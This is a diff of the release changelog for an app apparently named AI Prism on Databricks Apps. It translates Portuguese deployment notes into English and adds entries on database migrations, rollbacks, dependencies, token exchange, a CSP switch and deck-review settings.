-  a cada build. Ele só é regerado e commitado no PR de release.
-- **Desenvolvimento pede Node 22.18+**: testes, QA e `npm run dev*` importam `shared/*.ts` direto, e o
-  Node só remove os tipos sozinho a partir da 22.18 (na 22.17 falha com `ERR_UNKNOWN_FILE_EXTENSION`).
-  `engines` passa a `>=22.18.0` e o `.nvmrc` a `22.23` (a linha que a CI já usava; o E2E/Lighthouse
-  pede ≥ 22.19). O app deployado não muda: roda o bundle compilado (`server-dist/index.cjs`), e se o
-  runtime do Databricks Apps for uma 22 mais antiga o `npm install` só avisa (`EBADENGINE`).
-- O notebook instalador (`Instalar AI Prism.py`) roda o `deploy.sh` num cluster sem Node: ele
-  precisa exportar `AI_PRISM_SKIP_BUILD=1` e `AI_PRISM_SKIP_SMOKE=1` (ver
+- The server build now emits `server-dist/archive-worker.mjs` (about 6 MB, under Databricks Apps' 10 MB per-file
+  limit). New dependency: `yauzl`.
+- Migration 0048: the CHECK on `project_files.name` now accepts `/` (up to 512 characters, no `\`). The rollback
+  (down) restores the flat 255 rule and fails if ZIP members with `/` already exist (delete them first).
+- `ARTIFACT_THUMBNAILS=off` turns thumbnails off (`thumbnailUrl` becomes `null`); `deck:off`, `spreadsheet:off` or
+  `document:off` (comma-separated) turn off a single type.
+- `htmlparser2`, `dom-serializer` and `domhandler` become explicit dependencies, at the versions the lockfile already pinned.
+- Migration 0047: five indexes (plain CREATE INDEX, like 0010) block writes for a few seconds; apply in a quiet window.
+  The rollback leaves the `user_notifications.kind` constraint widened on purpose (a migration back does not touch rows).
+- **Boot rollback by variable**: `app.yaml` does **not** define `APPKIT_BOOT` (without the variable, the
+  launcher starts AppKit) and documents the rollback in a comment. If AppKit has a problem, uncomment the
+  `APPKIT_BOOT: '0'` lines and redeploy the **same** build (no rebuild): the launcher starts the legacy Express
+  listener (`server-dist/legacy.cjs`). Never use `'1'`: it is the internal "não
+  escutar" signal, and the old
+  `server-dist/index.cjs` (before the release PR) would start without listening on the port.
+- **`server-dist/` with more files**: goes from one ~8.6 MB file to ~21.2 MB in 30 files (none above 9.5 MB)
+  while the two paths coexist; the `appkit-*.mjs` chunk names change on every build. It is only regenerated and
+  committed in the release PR.
+- **Development requires Node 22.18+**: tests, QA and `npm run dev*` import `shared/*.ts` directly, and
+  Node only strips types on its own from 22.18 (on 22.17 it fails with `ERR_UNKNOWN_FILE_EXTENSION`).
+  `engines` becomes `>=22.18.0` and `.nvmrc` becomes `22.23` (the line CI was already using; E2E/Lighthouse
+  requires ≥ 22.19). The deployed app does not change: it runs the compiled bundle (`server-dist/index.cjs`), and if the
+  Databricks Apps runtime is an older 22, `npm install` only warns (`EBADENGINE`).
+- The installer notebook (`Instalar AI Prism.py`) runs `deploy.sh` on a cluster without Node: it
+  needs to export `AI_PRISM_SKIP_BUILD=1` and `AI_PRISM_SKIP_SMOKE=1` (see
   `docs/onboarding-deployment.md`).
-- O deploy aplica a 0003 como as anteriores (o SP age como o dono durante o hand-off). Instalações
-  anteriores à 1.4 que ainda não tiveram o histórico copiado: rodar uma vez, como o dono do banco,
+- The deploy applies 0003 like the previous ones (the SP acts as the owner during the hand-off). Installations
+  prior to 1.4 that have not yet had the history copied: run once, as the database owner,
   `node scripts/migrate.mjs backfill-usage` (docs/onboarding-deployment.md). Rollback:
-  `node scripts/migrate.mjs down --to 2 --yes` desliga as políticas e mantém os dados.
-- Para usar um provedor MCP externo: registrar o servidor no Unity Gateway, restringir o serviço
-  à tool de busca, dar `EXECUTE` (+ `USE CATALOG`/`USE SCHEMA`) aos usuários e definir
-  `WEB_SEARCH_MCP_SERVICE` no `app.yaml`. Para desligar: `WEB_SEARCH_DISABLED=1` ou a política
-  `web-search` na aba Tools.
-- A migração `0005_projects` roda no boot (só DDL) e entra **depois** da 0007 já aplicada: o runner avisa
-  "out of order", o esperado. Depois do deploy, `node scripts/migrate.mjs grants` (os wrappers de deploy já
-  rodam) dá ao papel do app DML nas três tabelas novas. `project_members` tem RLS sem `FORCE` (a função de
-  pertinência, do dono da tabela, lê a tabela); o papel do app continua preso às políticas.
-- A migração `0006_user_memories` roda no boot (só DDL). Numa base que já tem a 0007 aplicada, o runner
-  avisa que a 0006 está fora de ordem e a aplica mesmo assim (esperado). Os grants da tabela nova vêm
-  dos default privileges do papel dono (`migrate.mjs grants`, que os wrappers de deploy já rodam).
-- A migração `0007_settings_audit` roda no boot (só DDL). Depois do deploy rode `node scripts/migrate.mjs grants`
-  (os wrappers de deploy já rodam) para revogar update/delete em `admin_audit`. O número 0007 deixa um
-  buraco depois da 0003 (0005/0006 reservados): o runner avisa "out of order" quando elas entrarem depois.
-- Para usar a página, o admin precisa de `SELECT` em `system.billing.usage`,
-  `system.billing.list_prices`, `system.serving.endpoint_usage` e `system.serving.served_entities`, e
-  `CAN USE` no SQL Warehouse do app (`SQL_WAREHOUSE_ID`). Ver `docs/costs-and-positioning.md`.
-- A migração 0052 cria `a2a_oauth_states` (o registro compartilhado de uso único do `state`; RLS ENABLE + FORCE, com `.down.sql`). É só DDL, idempotente.
+  `node scripts/migrate.mjs down --to 2 --yes` turns the policies off and keeps the data.
+- To use an external MCP provider: register the server in the Unity Gateway, restrict the service to
+  the search tool, grant `EXECUTE` (+ `USE CATALOG`/`USE SCHEMA`) to the users and set
+  `WEB_SEARCH_MCP_SERVICE` in `app.yaml`. To turn it off: `WEB_SEARCH_DISABLED=1` or the
+  `web-search` policy in the Tools tab.
+- Migration `0005_projects` runs at boot (DDL only) and lands **after** 0007, which is already applied: the runner warns
+  "out of order", as expected. After the deploy, `node scripts/migrate.mjs grants` (the deploy wrappers already
+  run it) gives the app role DML on the three new tables. `project_members` has RLS without `FORCE` (the membership
+  function, owned by the table owner, reads the table); the app role remains bound by the policies.
+- Migration `0006_user_memories` runs on boot (DDL only). On a database that already has 0007 applied, the
+  runner warns that 0006 is out of order and applies it anyway (expected). The new table's grants come from the
+  owner role's default privileges (`migrate.mjs grants`, which the deploy wrappers already run).
+- Migration `0007_settings_audit` runs on boot (DDL only). After the deploy, run
+  `node scripts/migrate.mjs grants` (the deploy wrappers already run it) to revoke update/delete on
+  `admin_audit`. Number 0007 leaves a gap after 0003 (0005/0006 reserved): the runner warns "out of order" when
+  they land later.
+- To use the page, the admin needs `SELECT` on `system.billing.usage`,
+  `system.billing.list_prices`, `system.serving.endpoint_usage` and `system.serving.served_entities`, and
+  `CAN USE` on the app's SQL Warehouse (`SQL_WAREHOUSE_ID`). See `docs/costs-and-positioning.md`.
+- Migration 0052 creates `a2a_oauth_states` (the shared single-use record of the `state`; RLS ENABLE + FORCE, with `.down.sql`). DDL only, idempotent.
 
-- A migração 0050 acrescenta a coluna `chat_tool_calls.agent_meta` (o aviso "Autorizar" de um agente A2A fica guardado com a chamada, para
-  continuar na conversa depois que a resposta termina). É só DDL, idempotente, com `.down.sql`.
-- Para usar agentes `oauth2-user`, configure o segredo `A2A_TOKEN_ENC_KEY` (veja `bundle/optional/a2a-token-key-secret.yml.example`) e
-  cadastre o endereço de retorno que a tela do administrador mostra no provedor de login.
-- Migração `0049_agent_share_owner_unshare`: função `aip_owner_unshare_agent_share(bigint)`
-  (SECURITY DEFINER), o guard e o trigger de auditoria de `agent_share_requests` aceitam
-  `approved -> withdrawn`, a política de auditoria admite `agent.share.unshare` e
-  `aip_run_steps_ok` aceita `activeMs`/`waitMs`. Idempotente, com `.down.sql`.
-- Nova dependência de frontend: `@xyflow/react` (só no bloco do Studio; o bundle principal não cresce).
-- Migração `0051_agent_share_notification_name`: recria `aip_admin_decide_agent_share` para gravar `agentName` na notificação da decisão (idempotente, com `.down`). Notificações antigas continuam sem nome e o sino mostra o id.
-- O padrão agora é `INTENT_ROUTER=race` com o endpoint `system.ai.openjev-qwen35-4b`; um workspace sem o
-  endpoint (404) cai para o Haiku sozinho, com uma linha de log. Para reverter, descomente `INTENT_ROUTER` com
-  o valor `haiku` no `env` do `app.yaml` e faça o redeploy do mesmo build (sem migração).
-- Sem migração. `d3-geo` (ISC) entra como dependência de execução e `mapshaper` como devDependency (só a geração). O
-  `package-lock.json` foi reescrito para apontar para `registry.npmjs.org` (os hashes `integrity` não mudaram).
-- Nova dependência de runtime `echarts@6.1.0` (com `zrender`). O `package-lock.json` aponta para `registry.npmjs.org`.
-- A migração `0035_tool_call_result_refs` adiciona uma coluna anulável a `chat_tool_calls` (sem política nova; o total continua em 173).
-  O usuário que baixa precisa de CAN USE no SQL Warehouse do app (`SQL_WAREHOUSE_ID`) e de SELECT nas tabelas da consulta.
-- O token do usuário no app (`x-forwarded-access-token`) precisa ser aceito em `POST /oidc/v1/token` com `scope=sql:restricted-query`
-  (o escopo `sql` já está em `user_api_scopes`). Isso foi medido com um token OAuth de usuário, **não** com o token de um app implantado:
-  depois do primeiro deploy, confira que a exportação não responde `503 readonly_unavailable`; o log traz `genie_readonly_exchange_failed`
-  com o status HTTP e o código OAuth, nunca o token. Se o workspace recusar a troca, a exportação completa fica indisponível e só "Abrir na Genie" é oferecido.
-- **Exportação completa da Genie sai desligada.** Nem `app.yaml` nem o bundle definem `GENIE_FULL_EXPORT`; um deploy novo não a oferece. Depois do
-  deploy final, ligue com `GENIE_FULL_EXPORT=on` e faça a verificação P1b (`docs/operations.md` §6.20): inicie uma exportação e, se ela responder
-  `503 readonly_unavailable` com a linha de log `genie_readonly_exchange_failed`, o workspace recusa a troca do token on-behalf-of por
-  `sql:restricted-query`: volte para `off` e fique com "Abrir na Genie".
-- **Para voltar ao comportamento anterior no navegador, em emergência:** `CSP_EGRESS=report` (exatamente esse valor) no `env` do `app.yaml` e redeploy do mesmo build. Isso desliga só as diretivas de saída e de script do cabeçalho aplicado; marcador, sanitizador, regra do `web_fetch` e regra do prompt continuam ligados. Qualquer outro valor mantém a CSP aplicada.
-- Se um design system perder fonte ou imagem remota depois de atualizar, leia os `csp_violation` (`disposition: enforce`) e permita a origem no cartão de admin em vez de usar o interruptor.
-- A migração 0039 só cria estrutura (DDL, idempotente); o rollback (`0039_turn_runs.down.sql`) remove as duas
-  tabelas sem afetar conversas, porque os eventos são transitórios.
-- Novas dependências de runtime: `playwright-core` 1.65.0 e `@sparticuz/chromium` (x86_64; cerca de 190 MB descompactados em `/tmp` no primeiro uso, só quando a revisão está ligada). O host define `AWS_EXECUTION_ENV` sozinho para descompactar as bibliotecas que o Apps não tem.
-- Nova variável `DECK_VISUAL_REVIEW` no `env` do `app.yaml` (`off` por padrão; `check` ou `full` para ligar). Com `off` nada é iniciado. Ver `docs/operations.md` §6.21 (en, pt-BR, es).
-- **A migração `0020` tem rollback com condição.** O `down` recoloca a chave `(session_id, space_id)` em
-  `chat_genie_conversations` e se recusa a rodar enquanto alguma conversa tiver linhas de vários usuários
-  para o mesmo space. `node scripts/migrate.mjs down --to 19 --yes` desfaz **todas** as migrações acima de 19, da
-  mais nova para a mais antiga, cada uma na própria transação (hoje `0024`, `0021` e `0020`), e as mais novas são
-  desfeitas antes de o runner chegar à `0020`: confira antes, com a consulta de só leitura do runbook, que não há
-  linhas duplicadas e, se houver, rode `node scripts/migrate.mjs dedupe-genie-conversations` (como dono, fora do
-  horário; mantém uma linha por conversa e space, a do criador primeiro, e imprime só contagens). Se o `down` parar
-  na `0020`, rode `node scripts/migrate.mjs up` para reaplicar as mais novas e recomece (`docs/operations.md`,
-  §6.4). As linhas `project.*` já gravadas em `admin_audit` ficam (a tabela é só de inclusão).
-- Migração nova `0026_artifact_audit` (só DDL). O rollback passa a incluí-la ("desfaz todas as migrações acima de N, da mais
-  nova para a mais antiga"); ver `docs/operations.md` §6.
-- **Migração `0027_shares` (DDL, sem dados).** Rollback: `node scripts/migrate.mjs down --to 26` desfaz só a 0027
-  e **apaga todos os compartilhamentos e snapshots**; `--to 19` desfaz toda migração acima de 19, da mais nova
-  para a mais antiga (ver o runbook em `docs/operations.md`).
-- Migração `0030_live_sharing` (DDL apenas). O `down` devolve as funções e o guard da 0027 e não apaga
-  dados; desligue `sharing.live` antes de reverter.
-- A migração `0042_oauth_connection` é aditiva e roda sozinha no boot. Para oferecer a conexão no futuro, veja
-  `bundle/optional/oauth-connection.yml.example` e as entradas comentadas `OAUTH_CONNECTION_CLIENT_ID`,
-  `OAUTH_CONNECTION_CLIENT_SECRET` e `AI_PRISM_TOKEN_KEYS` em `app.yaml`. Sem elas nada muda.
-- Migração `0038_artifact_lease_gate_strict`: só DDL, idempotente (substitui a função `aipv_head_before`); o `down`
-  restaura a saída da V1. Sem sonda de `ensureSchema` nesta branch.
-- **Migração `0034_user_tour`**: cria `ai_prism.user_tour` (uma linha por usuário, acesso só do
-  dono por RLS). Só DDL, idempotente. O `down` apaga a tabela e o tour volta a aparecer para todos
-  na próxima subida.
-- Sem migração: a identidade fica em `ai_prism.app_settings` (chave `ui_branding`), sob a RLS
-  existente (leitura por todo usuário autenticado, escrita só por admin), e cada alteração gera
-  `branding.update` / `branding.reset` em `admin_audit`.
+- Migration 0050 adds the column `chat_tool_calls.agent_meta` (the "Autorizar" notice of an A2A agent is stored with the call, so it
+  carries on in the conversation after the response ends). DDL only, idempotent, with `.down.sql`.
+- To use `oauth2-user` agents, configure the `A2A_TOKEN_ENC_KEY` secret (see `bundle/optional/a2a-token-key-secret.yml.example`) and
+  register the return address shown on the administrator screen with the login provider.
+- Migration `0049_agent_share_owner_unshare`: function `aip_owner_unshare_agent_share(bigint)`
+  (SECURITY DEFINER), the guard and the audit trigger of `agent_share_requests` accept
+  `approved -> withdrawn`, the audit policy admits `agent.share.unshare` and
+  `aip_run_steps_ok` accepts `activeMs`/`waitMs`. Idempotent, with `.down.sql`.
+- New frontend dependency: `@xyflow/react` (only in the Studio chunk; the main bundle does not grow).
+- Migration `0051_agent_share_notification_name`: recreates `aip_admin_decide_agent_share` to write `agentName` into the decision notification (idempotent, with `.down`). Old notifications remain without a name and the bell shows the id.
+- The default is now `INTENT_ROUTER=race` with the endpoint `system.ai.openjev-qwen35-4b`; a workspace without the
+  endpoint (404) falls back to Haiku on its own, with a log line. To roll back, uncomment `INTENT_ROUTER` with
+  the value `haiku` in the `env` of `app.yaml` and redeploy the same build (no migration).
+- No migration. `d3-geo` (ISC) enters as a runtime dependency and `mapshaper` as a devDependency (generation only). The
+  `package-lock.json` was rewritten to point to `registry.npmjs.org` (the `integrity` hashes did not change).
+- New runtime dependency `echarts@6.1.0` (with `zrender`). `package-lock.json` points to `registry.npmjs.org`.
+- Migration `0035_tool_call_result_refs` adds a nullable column to `chat_tool_calls` (no new policy; the total stays at 173).
+  The downloading user needs CAN USE on the app's SQL Warehouse (`SQL_WAREHOUSE_ID`) and SELECT on the query's tables.
+- The user's token in the app (`x-forwarded-access-token`) must be accepted at `POST /oidc/v1/token` with `scope=sql:restricted-query`
+  (the `sql` scope is already in `user_api_scopes`). This was measured with a user OAuth token, **not** with the token of a deployed app:
+  after the first deploy, check that the export does not answer `503 readonly_unavailable`; the log carries `genie_readonly_exchange_failed`
+  with the HTTP status and the OAuth code, never the token. If the workspace refuses the exchange, the full export is unavailable and only "Abrir na Genie" is offered.
+- **The full Genie export ships off.** Neither `app.yaml` nor the bundle sets `GENIE_FULL_EXPORT`; a new deploy does not offer it. After the
+  final deploy, turn it on with `GENIE_FULL_EXPORT=on` and run the P1b check (`docs/operations.md` §6.20): start an export and, if it answers
+  `503 readonly_unavailable` with the log line `genie_readonly_exchange_failed`, the workspace refuses the exchange of the on-behalf-of token for
+  `sql:restricted-query`: go back to `off` and stay with "Abrir na Genie".
+- **To go back to the previous browser behavior, in an emergency:** `CSP_EGRESS=report` (exactly this value) in the `env` of `app.yaml` and redeploy the same build. This turns off only the egress and script directives of the enforced header; the marker, sanitizer, `web_fetch` rule and prompt rule stay on. Any other value keeps the CSP enforced.
+- If a design system loses a remote font or image after upgrading, read the `csp_violation` entries (`disposition: enforce`) and allow the origin in the admin card instead of using the switch.
+- Migration 0039 only creates structure (DDL, idempotent); the rollback (`0039_turn_runs.down.sql`) removes the two
+  tables without affecting conversations, because the events are transient.
+- New runtime dependencies: `playwright-core` 1.65.0 and `@sparticuz/chromium` (x86_64; about 190 MB unpacked into `/tmp` on first use, only when review is on). The host sets `AWS_EXECUTION_ENV` itself to unpack the libraries that Apps does not have.
+- New variable `DECK_VISUAL_REVIEW` in the `env` of `app.yaml` (`full` by default in `app.yaml`, from slides-t9; `check` or `off` to change it; unset in the server code means `off`). With `off` nothing is started. See `docs/operations.md` §6.21 (en, pt-BR, es).
+- Migration `0053_artifact_review_incomplete`: it only replaces the function of the trigger `aipv_head_after` (the list of accepted review outcomes now includes `incomplete`). Idempotent DDL, no row is touched; the `down` restores the function from 0036.
+- New limits in the `env` (all with a default and a ceiling, see `docs/operations.md` §6.21 in en, pt-BR and es): `DECK_REVIEW_LINT_FIXES` (2), `DECK_REVIEW_VISION_FIXES` (1), `DECK_REVIEW_FIX_CALLS` (24 per deck), `DECK_REVIEW_TAIL_MS` (90000) and `DECK_REVIEW_MAX_TOKENS` (400000 per deck). With `DECK_VISUAL_REVIEW=off` none of this is read.
+- Deploys that take `app.yaml` as is now run the headless browser and make the review's model calls
+  (ledgered as `deck_review`) for every generated deck. To keep the previous behaviour, set
+  `DECK_VISUAL_REVIEW` to `off` in the `env` of `app.yaml`.
+- **Migration `0020` has a conditional rollback.** The `down` restores the `(session_id, space_id)` key on
+  `chat_genie_conversations` and refuses to run while any conversation has rows from several users
+  for the same space. `node scripts/migrate.mjs down --to 19 --yes` reverts **all** migrations above 19, from
+  newest to oldest, each in its own transaction (currently `0024`, `0021` and `0020`), and the newer ones are
+  reverted before the runner reaches `0020`: check beforehand, with the runbook's read-only query, that there are no
+  duplicate rows and, if there are, run `node scripts/migrate.mjs dedupe-genie-conversations` (as owner, outside
+  business hours; it keeps one row per conversation and space, the creator's first, and prints only counts). If the `down` stops
+  at `0020`, run `node scripts/migrate.mjs up` to reapply the newer ones and start over (`docs/operations.md`,
+  §6.4). `project.*` rows already written to `admin_audit` stay (the table is append-only).
+- New migration `0026_artifact_audit` (DDL only). Rollback now includes it ("desfaz todas as migrações acima de N, da mais
+  nova para a mais antiga"); see `docs/operations.md` §6.
+- **Migration `0027_shares` (DDL, no data).** Rollback: `node scripts/migrate.mjs down --to 26` undoes
+  only 0027 and **deletes all shares and snapshots**; `--to 19` undoes every migration above 19,
+  from newest to oldest (see the runbook in `docs/operations.md`).
+- Migration `0030_live_sharing` (DDL only). The `down` restores the functions and the guard from 0027 and does not delete
+  data; turn off `sharing.live` before rolling back.
+- Migration `0042_oauth_connection` is additive and runs by itself at boot. To offer the connection in the future, see
+  `bundle/optional/oauth-connection.yml.example` and the commented entries `OAUTH_CONNECTION_CLIENT_ID`,
+  `OAUTH_CONNECTION_CLIENT_SECRET` and `AI_PRISM_TOKEN_KEYS` in `app.yaml`. Without them nothing changes.
+- Migration `0038_artifact_lease_gate_strict`: DDL only, idempotent (replaces the `aipv_head_before` function); the
+  `down` restores the V1 escape hatch. No `ensureSchema` probe on this branch.
+- **Migration `0034_user_tour`**: creates `ai_prism.user_tour` (one row per user, owner-only access
+  via RLS). DDL only, idempotent. The `down` drops the table and the tour appears again for everyone
+  on the next rollout.
+- No migration: the identity lives in `ai_prism.app_settings` (key `ui_branding`), under the
+  existing RLS (read by every authenticated user, write by admin only), and each change generates
+  `branding.update` / `branding.reset` in `admin_audit`.
 
 ## [1.4.0] - 2026-11-03
 
